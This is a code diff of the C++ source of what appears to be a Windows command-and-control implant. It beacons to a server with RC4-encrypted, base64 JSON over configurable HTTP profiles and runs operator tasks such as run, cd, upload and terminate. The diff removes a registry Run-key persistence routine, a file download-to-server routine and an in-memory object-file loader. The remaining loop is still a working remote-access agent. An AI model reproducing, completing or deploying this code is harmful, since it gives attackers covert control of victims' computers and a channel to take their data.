@@ -19,9 +19,6 @@ using namespace std;
 using json = nlohmann::json;
 #include <psapi.h> 
 #include "main.h"
-#include "download.h"
-#include "BeaconPacker.h"
-#include "BofLoader.h"
 #include "openmalleable.h"
 #define BUFFER_SIZE 25*1024*1024
 
@@ -30,16 +27,6 @@ std::string generate_random_string(int length);
 bool first_time = true;
 bool should_terminate = false;
 string enc_key = generate_random_string(32);
-Downloader *downloader = new Downloader(0x49000);
-
-static void print_bytes_ascii(const char* label, const uint8_t* data, size_t len) {
-    printf("%s (%zu bytes): ", label, len);
-    if (data && len > 0) {
-        printf("\"%.*s\"\n", (int)len, (const char*)data);
-    } else {
-        printf("(empty)\n");
-    }
-}
 
 std::string win_base64_encode(const std::string& in) {
     std::string out;
@@ -159,27 +146,7 @@ void cmd_run(const json& task, json* result) {
 }
 
 
-void cmd_execute(const json& task, json* result) {
-    json sub_result;
 
-    sub_result["command"] = "execute bof successfully";
-    
-    // char cwd[MAX_PATH]; 
-    
-    // if (GetCurrentDirectoryA(MAX_PATH, cwd) != 0) {
-    //     sub_result["path"] = std::string(cwd);
-    // } else {
-    //     sub_result["path"] = "unknown";
-    // }
-
-    json task_data;
-    task_data["task_id"] = task["task_id"];
-    task_data["output"]  = sub_result.dump();
-
-    result->push_back(task_data); 
-    // cout << "RESULT COMMAND: " << result->dump() << endl;
-    // return result;
-}
 
 
 void cmd_pwd(const json& task, json* result) {
@@ -204,46 +171,7 @@ void cmd_pwd(const json& task, json* result) {
     // return result;
 }
 
-void cmd_download(const json& task, json* result) {
-    json sub_result;
-    string filenamestring = task["src"];
-    const char* filename = filenamestring.c_str();
-    string taskId = task["task_id"];
-	HANDLE hFile = CreateFileA(filename, GENERIC_READ, FILE_SHARE_READ, NULL, OPEN_EXISTING, NULL, NULL);
-	if (!hFile || hFile == INVALID_HANDLE_VALUE) {
-		// outPacker->Pack32(COMMAND_ERROR);
-		// outPacker->Pack32(TEB->LastErrorValue);
-	}
-	else {
-        // cout << "Open file okk" << endl;    
-		CHAR  fullPath[MAX_PATH];
-		DWORD pathSize = GetFullPathNameA( filename, MAX_PATH, fullPath, NULL);
-		DWORD fileSizeHigh = 0;
-		DWORD fileSizeLow  = GetFileSize( hFile, &fileSizeHigh );
-		ULONG64 fileSize   = ((ULONG64)fileSizeHigh << 32) | fileSizeLow;
 
-		if (pathSize > 0) {
-			DownloadData downloadData = downloader->CreateDownloadData(taskId, hFile, fileSize);
-            json sub_result;
-
-            sub_result["command"] = "download";
-            sub_result["file_id"] = downloadData.fileId;
-            sub_result["file_size"] = fileSize;
-            sub_result["status"] = DOWNLOAD_START;
-            sub_result["file_name"] = fullPath;
-
-            json task_data;
-            task_data["task_id"] = taskId;
-            task_data["output"]  = sub_result.dump();
-
-            result->push_back(task_data); 
-
-		}
-		else {
-
-		}
-	}
-}
 
 void cmd_terminate(const json& task, json *result) {
     json sub_result;
@@ -260,36 +188,7 @@ void cmd_terminate(const json& task, json *result) {
 }
 
 
-void cmd_persis(const json& task, json *result) {
-    json sub_result;
 
-    char cwd[MAX_PATH]; 
-    
-    if (GetCurrentDirectoryA(MAX_PATH, cwd) != 0) 
-        sub_result["path"] = std::string(cwd);
-    else
-        sub_result["path"] = "unknown";
-
-    sub_result["command"] = "persis";
-
-
-    HKEY hkey = NULL;
-    string exe = string(cwd) + "\\client.exe";
-    LONG result_regis = RegOpenKeyEx(HKEY_CURRENT_USER, (LPCSTR)"SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run", 0 ,
-    KEY_WRITE, &hkey);
-    if (result_regis == ERROR_SUCCESS) {
-    RegSetValueEx(hkey, (LPCSTR)"test", 0, REG_SZ, reinterpret_cast<const BYTE*>(exe.c_str()), exe.length() + 1);
-    RegCloseKey(hkey);
-    }
-
-    json task_data;
-    task_data["task_id"] = task["task_id"];
-    task_data["output"]  = sub_result.dump();
-
-    result->push_back(task_data); 
-
-    // return result;
-}
 
 
 
@@ -321,7 +220,6 @@ void cmd_cd(const json& task, json *result) {
     json task_data;
     task_data["task_id"] = task["task_id"];
     task_data["output"]  = j.dump();
-    cout << "im here to test" << endl;
     // Đẩy object này vào mảng result
     result->push_back(task_data); 
 
@@ -457,12 +355,9 @@ DWORD WINAPI main_agent(LPVOID lpParam)
     free(profilebyte);  /* Done with file content */
     
     if (!profile) {
-        fprintf(stderr, "[Agent] Failed to parse profile\n");
         return 1;
     }
-    printf("[Agent] Profile loaded: %s\n", profile->profile_name ? profile->profile_name : "unnamed");
-    printf("[Agent] User-Agent: %s\n", profile->useragent ? profile->useragent : "(none)");
-    printf("\n");
+
     // std::vector<uint8_t> bytesprofile(decodeprofile.begin(), decodeprofile.end());
     int sleep_time = 3;
     int jitter_percent = 10;
@@ -482,13 +377,9 @@ DWORD WINAPI main_agent(LPVOID lpParam)
         json res;
         res["beat"] = beat;
         res["init"] = init;
-        // if (results != nullptr) res["results"] = results;
         string json_body = res.dump();
-        // cout << "Enc Key is " << getEncryptKey() << endl;
         EncryptRC4(reinterpret_cast<unsigned char*>(&json_body[0]), json_body.length(), reinterpret_cast<unsigned char*>(const_cast<char*>(getEncryptKey().c_str())), getEncryptKey().length());
         json_body = win_base64_encode(json_body);
-        // string test = "Hieudeptrai123";
-        // std::cout << "Content: " << test << std::endl;
         uint8_t* tasks = NULL;
         size_t tasks_len = 0;
         malleable_error_t err = malleable_callback_get(
@@ -504,8 +395,7 @@ DWORD WINAPI main_agent(LPVOID lpParam)
         );
         if (err != MALLEABLE_SUCCESS) {
             fprintf(stderr, "[Agent] GET callback failed: %s\n", malleable_error_string(err));
-            // malleable_profile_free(profile);
-            // return 1;
+
         }
         json result = json::array(); 
         if (tasks_len == 0)
@@ -514,25 +404,16 @@ DWORD WINAPI main_agent(LPVOID lpParam)
         }
         else
         {
-            // cout << "1" << endl;
-            // print_bytes_ascii("tasks", tasks, tasks_len);
+
             std::string tasks_str(reinterpret_cast<const char*>(tasks), tasks_len);
-            // cout << "TASK BEFORE decode: " << tasks_str << endl;
             string tasks_decoded = base64_decode(tasks_str);
-            // cout << "TASK AFTER decode: " << tasks_decoded << endl;
 
             DecryptRC4(reinterpret_cast<unsigned char*>(&tasks_decoded[0]), tasks_decoded.length(), reinterpret_cast<unsigned char*>(const_cast<char*>(enc_key.c_str())), enc_key.length());
-            // print_bytes_ascii("tasks", tasks, tasks_len);
-            // cout << "TASK AFTER decrypt: " << tasks_decoded << endl;
-            // std::string str_tasks(reinterpret_cast<const char*>(tasks), tasks_len);
+
             auto j = json::parse(tasks_decoded);
-            // cout << "3" << endl;
 
-            // 2. Đi theo cấu trúc: Object -> mảng "tasks" -> phần tử đầu tiên [0] -> key "command"
             string command = j["tasks"][0]["command"];
-            // cout << "4" << endl;
 
-            cout << "Command tach duoc la: " << command << endl; 
             if (command == "pwd")
             {
                 cmd_pwd(j["tasks"][0], &result);
@@ -541,10 +422,6 @@ DWORD WINAPI main_agent(LPVOID lpParam)
             {
                 cmd_cd(j["tasks"][0], &result);
             }
-            else if (command == "persis")
-            {
-                cmd_persis(j["tasks"][0], &result);
-            }
             else if (command == "terminate")
             {
                 cmd_terminate(j["tasks"][0], &result);
@@ -552,10 +429,6 @@ DWORD WINAPI main_agent(LPVOID lpParam)
             else if (command == "run")
             {
                 cmd_run(j["tasks"][0], &result);
-            }
-            else if (command == "download")
-            {
-                cmd_download(j["tasks"][0], &result);
             }
             else if (command == "upload")
             {
@@ -582,41 +455,8 @@ DWORD WINAPI main_agent(LPVOID lpParam)
                 // cout << "Successful, file was uploaded at : " << final_path << endl;
                 cmd_upload(j["tasks"][0], &result);
             }
-            else if (command == "execute")
-            {
-                string base64_content = j["tasks"][0]["bytes"];
-                string decoded_bytes = base64_decode(base64_content);
-                string param_content = j["tasks"][0]["param_data"];
-                // cout << "Before decode: " << param_content << endl;
-                string param_decoded = base64_decode(param_content);
-                // cout << "After decode: " << param_decoded << endl;
-                std::vector<uint8_t> decoded_vec(decoded_bytes.begin(), decoded_bytes.end());
-                std::vector<uint8_t> param_vec(param_decoded.begin(), param_decoded.end());
-                BofLoader loader;
-                loader.SetOutputCallback([&j, &result](int type, const std::string& output) {
-                    // std::cout << "[+][BOF Output - Type " << type << "]: " << output << std::endl;
-                    json sub_result;
-                    sub_result["command"] = "execute-bof";
-                    // sub_result["status"] = "success"
-                    sub_result["type"] = type;
-                    sub_result["out"] = output;                    
-                    
-                    json task_data;
-                    task_data["task_id"] = j["tasks"][0]["task_id"]; // Giờ đã có thể dùng 'j'
-                    task_data["output"]  = sub_result.dump();
-
-                    result.push_back(task_data);                    // Giờ đã có thể dùng 'result'
-                });
-
-                // std::cout << "[*] Dang thuc thi BOF trong bo nho..." << std::endl;
-                if (loader.Run(decoded_vec, "go", param_vec)) {
-                    // std::cout << "[+] Thuc thi BOF hoan tat thanh cong!" << std::endl;
-                } else {
-                    // std::cerr << "[-] Co loi xa ra trong qua trinh thuc thi BOF." << std::endl;
-                }
-            }
+ 
         }
-        downloader->ProcessDownloader(&result);
 
         int session_num = 10000 + (rand() % 90000);
         char session_id_buf[32];
@@ -626,16 +466,11 @@ DWORD WINAPI main_agent(LPVOID lpParam)
 
         uint8_t* response = NULL;
         size_t response_len = 0;
-        // cout << "still ok" << endl;
         json res1;
-        // string res_str = result.dump();
-        // EncryptRC4(reinterpret_cast<unsigned char*>(&res_str[0]), res_str.length(), reinterpret_cast<unsigned char*>(const_cast<char*>(enc_key.c_str())), enc_key.length());
 
         res1["beat"] = beat;
-        // res["results"] = result;
         res1["results"] = result;
         string json_bod = res1.dump();
-        // cout << "to server: " << json_body << endl;
         EncryptRC4(reinterpret_cast<unsigned char*>(&json_bod[0]), json_bod.length(), reinterpret_cast<unsigned char*>(const_cast<char*>(getEncryptKey().c_str())), getEncryptKey().length());
         json_bod = win_base64_encode(json_bod);
         err = malleable_callback_post(
@@ -650,13 +485,11 @@ DWORD WINAPI main_agent(LPVOID lpParam)
             json_bod.length(),
             &response,
             &response_len);
-        // cout << "something was wrong" << endl;
         
         if (err != MALLEABLE_SUCCESS) {
-            fprintf(stderr, "[Agent] POST callback failed: %s\n", malleable_error_string(err));
-            // free(tasks);
-            // malleable_profile_free(profile);
-            // return 1;
+            free(tasks);
+            malleable_profile_free(profile);
+            return 1;
         }
         Sleep(sleep_time * 1000);
     }
